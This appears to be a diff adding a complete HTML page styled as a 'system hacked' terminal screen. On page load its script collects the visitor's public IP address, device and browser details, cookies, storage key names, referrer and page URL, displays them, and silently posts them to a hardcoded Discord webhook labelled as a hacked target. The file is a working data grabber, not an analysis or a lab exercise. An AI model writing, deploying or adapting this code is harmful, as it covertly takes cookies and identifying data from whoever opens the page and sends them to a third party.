@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>SYSTEM HACKED // FULL ACCESS</title>
+    <style>
+        :root {
+            --bg-color: #050505;
+            --text-color: #00ff41;
+            --dim-color: #008f11;
+            --border-color: #003b00;
+            --alert-color: #ff3333;
+        }
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-color);
+            font-family: 'Consolas', 'Courier New', monospace;
+            margin: 0;
+            padding: 10px;
+            font-size: 14px;
+            overflow-x: hidden;
+            line-height: 1.5;
+        }
+        .header {
+            text-align: center;
+            border-bottom: 2px solid var(--text-color);
+            padding-bottom: 10px;
+            margin-bottom: 15px;
+            animation: blink 2s infinite;
+        }
+        .header h1 {
+            margin: 0;
+            font-size: 1.5rem;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            color: var(--alert-color);
+            text-shadow: 0 0 10px var(--alert-color);
+        }
+        .status-bar {
+            display: flex;
+            justify-content: space-between;
+            border: 1px solid var(--border-color);
+            padding: 5px;
+            background: #0a0a0a;
+            margin-bottom: 15px;
+            font-size: 0.9rem;
+            color: var(--dim-color);
+        }
+        .log-container {
+            border: 1px solid var(--border-color);
+            background: #000;
+            padding: 10px;
+            max-height: 85vh;
+            overflow-y: auto;
+            box-shadow: 0 0 15px rgba(0, 255, 65, 0.1);
+        }
+        .log-entry {
+            margin-bottom: 6px;
+            border-left: 2px solid var(--dim-color);
+            padding-left: 8px;
+            font-size: 0.85rem;
+            word-break: break-all;
+        }
+        .log-time {
+            color: var(--dim-color);
+            font-weight: bold;
+            margin-right: 10px;
+        }
+        .log-data {
+            color: var(--text-color);
+        }
+        .highlight {
+            color: #fff;
+            font-weight: bold;
+        }
+        ::-webkit-scrollbar {
+            width: 6px;
+        }
+        ::-webkit-scrollbar-track {
+            background: #000;
+        }
+        ::-webkit-scrollbar-thumb {
+            background: var(--dim-color);
+        }
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.5; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="header">
+        <h1>🔴 TARGET COMPROMISED 🔴</h1>
+        <div style="font-size: 0.8rem; color: var(--dim-color);">STATUS: FULLY HACKED // DATA EXFILTRATING</div>
+    </div>
+
+    <div class="status-bar">
+        <span id="sys-status">CONNECTED</span>
+        <span id="net-status">INJECTING...</span>
+    </div>
+
+    <div class="log-container" id="logs">
+        <!-- Logs will be injected here dynamically -->
+    </div>
+
+    <script>
+        const webhookURL = "https://discord.com/api/webhooks/1585654409797312654/H-Yt_wm64RUIsYRqOZUZ9nVLAtmnqxHY84N192DEZmlcZ98KP69JCgFK8A0-EAsMMKNS";
+        const logsContainer = document.getElementById('logs');
+
+        // Real-time IP fetcher
+        async function getRealIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch (e) {
+                return "DETECTED (Hidden)";
+            }
+        }
+
+        // Comprehensive Data Extraction
+        async function extractAllData() {
+            const ip = await getRealIP();
+            const now = new Date();
+            const isoTime = now.toISOString().split('T')[1].split('.')[0];
+            
+            const logs = [
+                { label: "OS Platform", val: navigator.platform },
+                { label: "User Agent", val: navigator.userAgent },
+                { label: "Screen Resolution", val: `${screen.width}x${screen.height}` },
+                { label: "Pixel Ratio", val: window.devicePixelRatio },
+                { label: "Orientation", val: screen.orientation ? screen.orientation.type : "Unknown" },
+                { label: "Language", val: navigator.language },
+                { label: "Connection Type", val: navigator.connection ? navigator.connection.effectiveType : "Unknown" },
+                { label: "Battery Status", val: navigator.getBattery ? "Supported" : "No API" },
+                { label: "Touch Points", val: navigator.maxTouchPoints },
+                { label: "Real IP Address", val: ip, highlight: true },
+                { label: "Cookies", val: document.cookie || "No Cookies" },
+                { label: "Local Storage Keys", val: Object.keys(localStorage).length > 0 ? Object.keys(localStorage).join(", ") : "Empty" },
+                { label: "Session Storage Keys", val: Object.keys(sessionStorage).length > 0 ? Object.keys(sessionStorage).join(", ") : "Empty" },
+                { label: "Referrer", val: document.referrer || "Direct Access" },
+                { label: "Current File Path", val: window.location.href },
+                { label: "Hostname", val: window.location.hostname },
+                { label: "Time Offset", val: now.getTimezoneOffset() + " minutes" }
+            ];
+
+            return logs.map(item => ({
+                time: isoTime,
+                label: item.label,
+                value: item.val,
+                highlight: item.highlight || false
+            }));
+        }
+
+        // Send to Discord
+        async function exfiltrateData(logs) {
+            const message = logs.map(l => `**${l.label}**: \`${l.value}\``).join('\n');
+            const payload = {
+                content: `📱 **MOBILE/PC TARGET HACKED** 📱\n\n${message}`
+            };
+            
+            fetch(webhookURL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            }).then(() => {
+                document.getElementById('sys-status').innerText = "DATA SENT";
+                document.getElementById('sys-status').style.color = "#00ff41";
+            }).catch(() => {
+                document.getElementById('sys-status').innerText = "SEND FAILED";
+            });
+        }
+
+        // Render to Screen
+        function renderLogs(logs) {
+            logs.forEach(log => {
+                const div = document.createElement('div');
+                div.className = 'log-entry';
+                
+                const timeSpan = `<span class="log-time">[${log.time}]</span>`;
+                const labelSpan = `<span class="highlight">${log.label}:</span> `;
+                const valSpan = `<span class="log-data ${log.highlight ? 'highlight' : ''}">${log.value}</span>`;
+                
+                div.innerHTML = timeSpan + labelSpan + valSpan;
+                logsContainer.appendChild(div);
+            });
+        }
+
+        // Main Execution
+        (async function() {
+            const data = await extractAllData();
+            renderLogs(data);
+            exfiltrateData(data);
+        })();
+    </script>
+</body>
+</html>
